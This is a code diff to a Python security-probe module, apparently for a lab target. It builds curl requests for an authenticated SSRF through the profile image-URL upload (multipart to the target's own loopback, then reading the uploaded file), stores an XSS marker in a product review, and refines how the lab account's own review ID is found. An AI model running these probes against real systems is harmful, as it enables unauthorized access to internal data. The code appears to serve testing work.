@@ -18,11 +18,13 @@ el detector: las sondas no llegaban a la evidencia.
   frente a control inexistente (modifica solo la reseña propia,
   nunca todas), más lectura diferencial de reseñas y track-order
   contando solo pedidos reales (sin el placeholder).
-- SSRF: ``/profile/image/url`` exige sesión y el campo como
-  formulario (``application/x-www-form-urlencoded``/multipart, vía
-  multer); con JSON el campo no llega, responde 302 a /profile sin
-  descargar nada (corrida 13). Fase 10.3 envía ``imageUrl`` como
-  formulario al loopback del propio blanco y lee el archivo subido.
+- SSRF: ``/profile/image/url`` exige sesión por cookie y el campo
+  en el formulario multipart del perfil (multer); con JSON o
+  urlencoded el campo puede no llegar y responde 302 a /profile sin
+  descargar nada (corridas 13 y 14). Fase 10.4 envía ``imageUrl``
+  como multipart (``curl -F``) al loopback del propio blanco, verifica
+  antes que el destino interno responde 200 y lee el archivo subido
+  tras cada paso (las lecturas idénticas ya no se deduplican).
 - Open redirect: la lista blanca se comprueba por subcadena, así que
   un destino marcador ``.invalid`` que lleve la URL permitida como
   parámetro/fragmento/ruta la supera. ``curl`` no sigue la
@@ -132,21 +134,27 @@ def accion_registro(base: str) -> list[str]:
                  "-H", "Content-Type: application/json", "-d", cuerpo)
 
 
-def accion_login(base: str) -> list[str]:
+def accion_login(base: str, intento: int = 0) -> list[str]:
     cuerpo = json.dumps({"email": EMAIL_LAB, "password": CLAVE_LAB})
+    extra = (["-H", f"X-Optimus-Intento: {intento}"]
+             if intento else [])
     return _curl(f"{base}/rest/user/login", "-X", "POST",
-                 "-H", "Content-Type: application/json", "-d", cuerpo)
+                 "-H", "Content-Type: application/json", *extra,
+                 "-d", cuerpo)
 
 
-def accion_whoami(base: str, token: str) -> list[str]:
+def accion_whoami(base: str, token: str,
+                  intento: int = 0) -> list[str]:
     """Identidad de la sesión de laboratorio (respaldo del id)."""
-    return _curl(f"{base}/rest/user/whoami",
+    sufijo = f"?optimus_intento={intento}" if intento else ""
+    return _curl(f"{base}/rest/user/whoami{sufijo}",
                  "-H", f"Authorization: Bearer {token}",
                  "-H", f"Cookie: token={token}")
 
 
-def accion_captcha(base: str) -> list[str]:
-    return _curl(f"{base}/rest/captcha")
+def accion_captcha(base: str, intento: int = 0) -> list[str]:
+    sufijo = f"?optimus_intento={intento}" if intento else ""
+    return _curl(f"{base}/rest/captcha{sufijo}")
 
 
 def acciones_sin_sesion(base: str) -> list[list[str]]:
@@ -187,28 +195,59 @@ def acciones_sin_sesion(base: str) -> list[list[str]]:
     ]
 
 
+def accion_crear_resena_lab(base: str, token: str, producto: int = 1,
+                            marcador_unico: str | None = None
+                            ) -> list[str]:
+    """Reseña propia con marcador único de la corrida (Fase 10.4)."""
+    auth = ["-H", f"Authorization: Bearer {token}",
+            "-H", f"Cookie: token={token}"]
+    mensaje = f"{MARCADOR_XSS} optimus-lab"
+    if marcador_unico:
+        mensaje += f" {marcador_unico}"
+    return _curl(f"{base}/rest/products/{producto}/reviews",
+                 "-X", "PUT", "-H", "Content-Type: application/json",
+                 *auth, "-d", _json_sin_metacaracteres({
+                     "message": mensaje, "author": EMAIL_LAB}))
+
+
+def accion_listar_resenas_lab(base: str, token: str,
+                              producto: int = 1,
+                              intento: int = 0) -> list[str]:
+    """Listado de reseñas; el intento varía el argv para reintentar.
+
+    Sin variar, la deduplicación global de argv de la corrida
+    descartaba los reintentos y las lecturas repetidas con estado
+    (causa SSRF/NoSQL de la corrida 14).
+    """
+    auth = ["-H", f"Authorization: Bearer {token}",
+            "-H", f"Cookie: token={token}"]
+    sufijo = f"?optimus_intento={intento}" if intento else ""
+    return _curl(f"{base}/rest/products/{producto}/reviews{sufijo}",
+                 *auth)
+
+
 def acciones_autenticadas(base: str, token: str,
                           usuario_id: int | None = None,
-                          captcha: tuple[int, str] | None = None
+                          captcha: tuple[int, str] | None = None,
+                          marcador_unico: str | None = None,
+                          producto_resena: int = 1
                           ) -> list[list[str]]:
     """XSS almacenado (reseña + feedback) y SSRF autenticado.
 
     Orden importante: primero se guarda el marcador y se lee el
-    listado; en SSRF se descarga el robots del loopback, se lee el
-    archivo subido con su contenido y solo después va el control
-    inexistente (que no debe producir ese contenido).
+    listado; en SSRF se verifica el destino interno, se descarga el
+    robots/versión del loopback, se lee el archivo subido con su
+    contenido y solo después va el control inexistente (que no debe
+    producir ese contenido). En realidad el control va primero para
+    el diferencial antes/después de la imagen guardada.
     """
     auth = ["-H", f"Authorization: Bearer {token}",
             "-H", f"Cookie: token={token}"]
     puerto = _puerto_de(base)
     acciones = [
-        # XSS almacenado en reseña de producto (vía servidor real).
-        _curl(f"{base}/rest/products/1/reviews", "-X", "PUT",
-              "-H", "Content-Type: application/json", *auth,
-              "-d", _json_sin_metacaracteres({
-                  "message": f"{MARCADOR_XSS} optimus-lab",
-                  "author": EMAIL_LAB})),
-        _curl(f"{base}/rest/products/1/reviews", *auth),
+        accion_crear_resena_lab(base, token, producto_resena,
+                                marcador_unico),
+        accion_listar_resenas_lab(base, token, producto_resena),
     ]
     if captcha is not None:
         captcha_id, respuesta = captcha
@@ -223,48 +262,66 @@ def acciones_autenticadas(base: str, token: str,
                   "-d", _json_sin_metacaracteres(cuerpo)),
             _curl(f"{base}/api/Feedbacks", *auth),
         ]
-    # SSRF autenticado (Fase 10.1): solo loopback del propio blanco,
-    # mismo puerto. Orden diferencial: control inexistente primero
-    # (en una SPA guarda el index.html, sin marcador interno), se lee
-    # la imagen; después la descarga interna y se lee otra vez. El
-    # marcador robusto es la versión de la API: robots.txt puede
-    # caer en el fallback SPA y no traer User-agent (causa probable
-    # de que la Fase 10 no disparara en la corrida real).
+    # Fase 10.4: destino interno verificable desde fuera (misma app):
+    # si /rest/admin/application-version o /robots.txt no responden
+    # 200 en el objetivo, el diagnóstico lo dice en ese paso y no se
+    # culpa a la descarga. Solo rutas del propio objetivo.
+    acciones += [
+        _curl(f"{base}/rest/admin/application-version", *auth),
+        _curl(f"{base}/robots.txt", *auth),
+    ]
+    # SSRF autenticado: solo loopback del propio blanco, mismo
+    # puerto. Orden diferencial: control inexistente primero (en una
+    # SPA guarda el index.html, sin marcador interno), se lee la
+    # imagen; después la descarga interna y se lee otra vez.
     def _image_url(url_interna: str) -> list[str]:
-        # Fase 10.3: formulario, no JSON. La ruta lee el campo vía
-        # multer/urlencoded; con JSON imageUrl no llega y responde
-        # 302 a /profile sin descargar (corrida 13, marcador False).
+        # Fase 10.4: multipart, como el formulario real del perfil
+        # (multer). Con JSON (corrida 13) o urlencoded (corrida 14)
+        # imageUrl no llegaba: 302 a /profile sin descargar. La
+        # sesión va por cookie token=, que es lo que lee la ruta
+        # (authenticatedUsers.get(req.cookies.token)).
         return _curl(f"{base}/profile/image/url", "-X", "POST",
-                     *auth, "--data-urlencode",
-                     f"imageUrl={url_interna}")
+                     *auth, "-F", f"imageUrl={url_interna}")
 
-    def _leer_subida() -> list[str] | None:
+    def _leer_subida(intento: int = 0) -> list[str] | None:
+        # Fase 10.4: cada lectura lleva intento distinto; sin eso la
+        # deduplicación global descartaba la segunda/tercera lectura
+        # (mismo argv, estado distinto tras cada descarga).
         if usuario_id is None:
             return None
+        sufijo = f"?optimus_intento={intento}" if intento else ""
         return _curl(
-            f"{base}/assets/public/images/uploads/{usuario_id}.jpg",
-            *auth)
+            f"{base}/assets/public/images/uploads/"
+            f"{usuario_id}.jpg{sufijo}", *auth)
 
     acciones.append(_image_url(
         f"http://localhost:{puerto}/optimus-inexistente-7f3a.txt"))
-    if (lectura := _leer_subida()) is not None:
+    if (lectura := _leer_subida(1)) is not None:
         acciones.append(lectura)
     acciones.append(_image_url(
         f"http://localhost:{puerto}/rest/admin/application-version"))
-    if (lectura := _leer_subida()) is not None:
+    if (lectura := _leer_subida(2)) is not None:
         acciones.append(lectura)
     acciones.append(_image_url(
         f"http://localhost:{puerto}/robots.txt"))
-    if (lectura := _leer_subida()) is not None:
+    if (lectura := _leer_subida(3)) is not None:
         acciones.append(lectura)
     return acciones
 
 
-def extraer_id_resena_lab(salida: str) -> str | None:
+def extraer_id_resena_lab(salida: str,
+                          marcador_unico: str | None = None
+                          ) -> str | None:
     """_id de la reseña propia de laboratorio en el listado, o None.
 
-    Se busca el objeto cuyo autor es la cuenta de laboratorio o cuyo
-    mensaje lleva el marcador; nunca se usa un _id ajeno.
+    Fase 10.4: prioridad al marcador único de la corrida; si no,
+    autor de laboratorio/marcador XSS eligiendo la más reciente (la
+    última del listado, no la de una corrida anterior). En JSON
+    truncado se busca el ``_id`` en una ventana a ambos lados del
+    marcador/autor: el orden de campos de MarsDB puede poner el
+    ``_id`` antes o después del mensaje y la salida se corta a
+    8 000 caracteres por la cabeza. Nunca se usa un _id ajeno: sin
+    marcador ni autor propio en la ventana, no se devuelve nada.
     """
     texto = salida or ""
     cuerpo = texto.split("\n\n", 1)[-1]
@@ -273,20 +330,32 @@ def extraer_id_resena_lab(salida: str) -> str | None:
     except (json.JSONDecodeError, TypeError):
         datos = None
     if isinstance(datos, dict) and isinstance(datos.get("data"), list):
-        for resena in datos["data"]:
-            if isinstance(resena, dict) and resena.get("_id") and (
-                    resena.get("author") == EMAIL_LAB
-                    or "optimus-xss-7f3a" in str(
-                        resena.get("message", ""))):
+        resenas = [r for r in datos["data"] if isinstance(r, dict)
+                   and r.get("_id")]
+        if marcador_unico:
+            for resena in reversed(resenas):
+                if marcador_unico in str(resena.get("message", "")):
+                    return str(resena["_id"])
+        for resena in reversed(resenas):
+            if resena.get("author") == EMAIL_LAB or \
+                    "optimus-xss-7f3a" in str(
+                        resena.get("message", "")):
                 return str(resena["_id"])
         return None
-    # JSON truncado: ventana acotada al siguiente objeto.
-    for m in re.finditer(r'"_id"\s*:\s*"([^"]+)"', texto):
-        resto = texto[m.end():]
-        corte = resto.find('"_id"')
-        ventana = resto[:corte if corte >= 0 else 600]
-        if EMAIL_LAB in ventana or "optimus-xss-7f3a" in ventana:
-            return m.group(1)
+    anclas = [a for a in (marcador_unico, EMAIL_LAB,
+                          "optimus-xss-7f3a") if a]
+    for ancla in anclas:
+        posiciones = [m.start() for m in re.finditer(
+            re.escape(ancla), texto)]
+        # La más reciente primero: última aparición del ancla.
+        for pos in reversed(posiciones):
+            ventana_ini = max(0, pos - 700)
+            ventana = texto[ventana_ini:pos + 700]
+            candidatos = [(abs(ventana_ini + m.start() - pos),
+                           m.group(1)) for m in re.finditer(
+                r'"_id"\s*:\s*"([^"]+)"', ventana)]
+            if candidatos:
+                return min(candidatos)[1]
     return None
 
 
